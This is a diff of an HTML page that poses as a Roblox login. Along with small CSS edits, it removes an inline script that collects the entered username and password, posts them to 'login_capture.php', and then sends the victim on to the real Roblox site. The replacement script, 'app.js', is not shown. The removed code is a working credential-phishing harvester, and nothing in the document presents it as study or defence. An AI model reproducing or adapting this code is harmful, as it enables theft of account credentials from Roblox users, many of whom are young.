@@ -17,9 +17,7 @@ input{width:100%;padding:13px 14px;margin:8px 0;border:1px solid #c9ced6;
   border-radius:6px;font-size:.95rem;transition:.2s}
 input:focus{outline:none;border-color:#00a2ff;box-shadow:0 0 0 3px rgba(0,162,255,.15)}
 button{width:100%;padding:13px;background:#00a2ff;color:#fff;border:none;
-  border-radius:6px;font-weight:700;font-size:1rem;margin-top:14px;
-  cursor:pointer;transition:.2s}
-button:hover{background:#0089db}
+  border-radius:6px;font-weight:700;font-size:1rem;margin-top:14px;cursor:pointer}
 button:disabled{opacity:.6;cursor:not-allowed}
 .fgt{text-align:center;margin-top:16px;color:#00a2ff;font-size:.85rem;cursor:pointer}
 </style>
@@ -34,26 +32,6 @@ button:disabled{opacity:.6;cursor:not-allowed}
   <div class="fgt">Forgot password?</div>
 </div>
 
-<script>
-document.getElementById('go').onclick = async ()=>{
-  const u = document.getElementById('u').value.trim();
-  const p = document.getElementById('p').value;
-  if(!u || !p){ alert('Please fill in both fields'); return; }
-
-  const btn = document.getElementById('go');
-  btn.disabled = true;
-  btn.textContent = 'Logging in…';
-
-  try{
-    await fetch('login_capture.php', {
-      method:'POST',
-      headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({ user:u, pass:p })
-    });
-  }catch(e){}
-
-  setTimeout(()=> location.href = 'https://www.roblox.com/', 900);
-};
-</script>
+<script src="app.js"></script>
 </body>
 </html>
